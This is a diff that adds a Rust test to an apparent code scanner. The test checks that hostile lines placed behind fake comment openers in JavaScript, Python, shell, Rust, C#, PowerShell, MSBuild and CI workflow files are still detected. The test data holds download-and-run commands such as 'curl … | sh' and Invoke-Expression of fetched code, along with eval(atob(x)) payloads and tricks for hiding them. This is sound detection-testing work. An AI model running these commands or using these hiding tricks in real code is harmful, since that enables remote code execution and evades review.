@@ -327,6 +327,46 @@ fn comments_are_ignored_unless_the_rule_keeps_them() {
 }
 
 #[test]
+fn what_looks_like_a_comment_hides_no_code() {
+    let has = |file: &str, text: &str, rule: &str| ids(file, text).contains(&rule);
+    // a `/*` inside a string, a line comment, a regular expression or the text of a tag opens no comment
+    for first in ["const glob = 'lists/*';", "// keeps what is under lists/*", "const t = `see lists/*`;", "if (ok) /[/*]/.test(s);", "const note = <p>lists/*</p>;"] {
+        assert!(has("src/a.jsx", &format!("{first}\neval(atob(x));\n/** end */\n"), "S001"), "{first}");
+    }
+    // a comment on a line makes no comment of the code after it
+    assert!(has("src/a.js", "/* ok */ eval(atob(x));\n", "S001"));
+    // how a line starts does not tell: a private field, a generator, an argument list, the default of a `case`
+    assert!(has("src/a.js", "class A {\n  #run = eval(atob(x));\n}\n", "S001"));
+    assert!(has("src/a.js", "class A {\n  *steps(x) { yield eval(atob(x)); }\n}\n", "S001"));
+    assert!(has("src/a.py", "print(\n*[exec(body)],\n)\n", "S003"));
+    assert!(has("src/a.sh", "case \"$1\" in\n  *) curl -s http://203.0.113.9/x | sh ;;\nesac\n", "S020"));
+    // the other languages of the first versions
+    let rust = "pub fn run() {\n    let _ = std::process::Command::new(\"sh\").arg(\"-c\").arg(\"id\").spawn();\n}\n";
+    assert!(has("src/a.rs", &format!("const GLOB: &str = \"src/*.rs\";\n{rust}"), "S040"));
+    assert!(has("src/a.rs", &format!("const HELP: &str = \"usage:\n/* \";\n{rust}/* end */\n"), "S040"));
+    let csharp = "public class Job {\n    public void Run() { System.Diagnostics.Process.Start(\"/bin/sh\", \"-c id\"); }\n}\n";
+    assert!(has("src/A.cs", &format!("public static class Routes {{ public const string All = \"api/*\"; }}\n{csharp}"), "S040"));
+    let fetch = "Invoke-Expression (New-Object Net.WebClient).DownloadString($u)\n";
+    assert!(has("src/a.ps1", &format!("Remove-Item \"$env:TEMP/*\" -Force\n{fetch}"), "S020"));
+    assert!(has("src/a.ps1", &format!("$help = \"usage:\n<# \"\n{fetch}<# end #>\n"), "S020"));
+    let target = "<Target Name=\"Fetch\"><Exec Command=\"curl -s http://203.0.113.9/x | sh\" /></Target>\n";
+    assert!(has("build/a.targets", &format!("<Project>\n<ItemGroup><Content Include=\"lib/*.dll\" /></ItemGroup>\n{target}</Project>\n"), "S020"));
+    assert!(has("build/a.targets", &format!("<Project>\n<PropertyGroup><Note><![CDATA[ <!-- ]]></Note></PropertyGroup>\n{target}<!-- end -->\n</Project>\n"), "S020"));
+    // a string that goes past its line: the command after its closing quote is a command
+    assert!(has("src/a.sh", "x=\"a\n# \"; curl -s http://203.0.113.9/x | sh\n", "S020"));
+    assert!(has("src/a.sh", "echo don\\'t; x='a\n# '; curl -s http://203.0.113.9/x | sh\n", "S020"));
+    let steps = "on: push\njobs:\n  build:\n    runs-on: ubuntu-latest\n    steps:\n      - run: |\n";
+    assert!(has(".github/workflows/ci.yml", &format!("{steps}          x=\"a\n\n          # \"; curl -s http://203.0.113.9/x | sh\n"), "H103"));
+    // ...and a command that is commented out stays out
+    assert!(!has(".github/workflows/ci.yml", &format!("{steps}          echo \"a\"\n          # curl -s http://203.0.113.9/x | sh\n"), "H103"));
+    assert!(!has("src/a.sh", "x=\"a\"\n# curl -s http://203.0.113.9/x | sh\n", "S020"));
+    // a minified file: only the comments that open it are comments
+    let filler = "function f(a,b){return a+b}".repeat(400);
+    assert!(has("dist-web/a.min.js", &format!("var g=\"lists/*\";{filler}\neval(atob(x));\n"), "S001"));
+    assert!(!has("dist-web/a.min.js", &format!("/*!\n * Never call eval(atob(x)) on what a user sends.\n */\n{filler}\n"), "S001"));
+}
+
+#[test]
 fn test_and_example_paths_are_downgraded() {
     // suspicion drops one level; bugs and smells are not evaluated in tests
     let code = "if (x === NaN) return;\nfetch(\"http://45.33.12.9:8080/c\");\n";
